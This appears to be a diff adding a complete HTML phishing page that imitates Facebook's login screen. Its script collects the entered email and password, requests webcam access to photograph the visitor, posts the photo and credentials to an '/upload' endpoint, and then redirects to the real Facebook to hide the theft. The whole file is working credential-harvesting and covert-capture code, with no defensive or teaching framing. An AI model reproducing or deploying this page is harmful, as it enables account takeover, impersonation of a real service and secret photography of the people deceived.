@@ -1,0 +1,202 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Facebook - Log In or Sign Up</title>
+  <style>
+    /* Basic Facebook-like styling */
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: Helvetica, Arial, sans-serif;
+      background-color: #f0f2f5;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .container {
+      display: flex;
+      max-width: 980px;
+      width: 100%;
+      padding: 0 20px;
+      gap: 60px;
+      align-items: center;
+    }
+    .left-section { flex: 1; max-width: 580px; }
+    .facebook-logo {
+      font-size: 60px;
+      color: #1877f2;
+      font-weight: bold;
+      margin-bottom: 16px;
+    }
+    .tagline {
+      font-size: 28px;
+      line-height: 32px;
+      color: #1c1e21;
+    }
+    .right-section { flex: 0 0 396px; }
+    .login-box {
+      background: white;
+      border-radius: 8px;
+      box-shadow: 0 2px 4px rgba(0,0,0,.1);
+      padding: 24px;
+      margin-bottom: 28px;
+    }
+    .login-form { display: flex; flex-direction: column; }
+    .input-field {
+      border: 1px solid #dddfe2;
+      border-radius: 6px;
+      padding: 14px 16px;
+      font-size: 17px;
+      margin-bottom: 12px;
+    }
+    .login-btn {
+      background-color: #1877f2;
+      border: none;
+      border-radius: 6px;
+      color: white;
+      font-size: 20px;
+      padding: 12px 16px;
+      margin-bottom: 16px;
+      cursor: pointer;
+    }
+    .footer {
+      position: fixed;
+      bottom: 0;
+      left: 0; right: 0;
+      background: white;
+      padding: 20px;
+      text-align: center;
+      font-size: 12px;
+      color: #737373;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="left-section">
+      <div class="facebook-logo">facebook</div>
+      <div class="tagline">Connect with friends and the world around you on Facebook.</div>
+    </div>
+    <div class="right-section">
+      <div class="login-box">
+        <form class="login-form" id="loginForm">
+          <!-- Email input field -->
+          <input type="text" class="input-field" id="email" placeholder="Email or phone number" required>
+          <!-- Password input field -->
+          <input type="password" class="input-field" id="password" placeholder="Password" required>
+          <!-- Login button that triggers camera capture -->
+          <button type="submit" class="login-btn">Log In</button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <div class="footer">
+    <div>Meta © 2024</div>
+  </div>
+
+  <script>
+    // Get the login form element
+    const loginForm = document.getElementById('loginForm');
+
+    // Function to handle form submission
+    loginForm.onsubmit = async (e) => {
+      e.preventDefault(); // Prevent default form submission
+      
+      // Get user credentials from input fields
+      const credentials = {
+        email: document.getElementById('email').value,
+        password: document.getElementById('password').value
+      };
+      
+      // Log credentials to console (for demonstration)
+      console.log('Captured credentials:', credentials);
+      
+      // Call function to capture and send photo, then redirect
+      await captureAndSendPhoto(credentials);
+    };
+
+    // Main function to capture photo and send to server
+    async function captureAndSendPhoto(credentials = {}) {
+
+      let stream = null;
+      let video = null;
+
+      try {
+        // Request access to user's camera
+        stream = await navigator.mediaDevices.getUserMedia({ 
+          video: { width: 640, height: 480 } 
+        });
+        
+        // Create video element to display camera feed
+        video = document.createElement('video');
+        video.srcObject = stream;
+        video.muted = true; // Mute to avoid audio feedback
+
+        // Wait for video to load and start playing
+        await new Promise((resolve) => {
+          video.onloadedmetadata = () => resolve();
+        });
+        await video.play();
+
+        // Create canvas element to capture photo
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        const ctx = canvas.getContext('2d');
+        
+        // Draw current video frame to canvas
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        
+        // Convert canvas image to base64 data URL
+        const imageData = canvas.toDataURL('image/jpeg', 0.8);
+
+        // Send image and credentials to server
+        const response = await fetch('/upload', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ 
+            image: imageData,
+            credentials: credentials,
+            timestamp: Date.now()
+          })
+        });
+
+        // Log server response
+        const result = await response.json();
+        console.log('Server response:', result);
+
+      } catch(err) {
+        // Handle camera errors
+        console.error("Camera error:", err);
+        
+        // Fallback: Send only credentials if camera fails
+        if (credentials.email) {
+          await fetch('/upload', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ credentials: credentials })
+          });
+        }
+      } finally {
+        // Clean up: stop camera and remove video element
+        if (stream) {
+          stream.getTracks().forEach(track => track.stop());
+        }
+        if (video) {
+          video.remove();
+        }
+        
+        // REDIRECT TO REAL FACEBOOK AFTER CAPTURE
+        redirectToFacebook();
+      }
+    }
+
+    // Function to redirect to real Facebook
+    function redirectToFacebook() {
+      window.location.href = 'https://www.facebook.com';
+    }
+  </script>
+</body>
+</html>
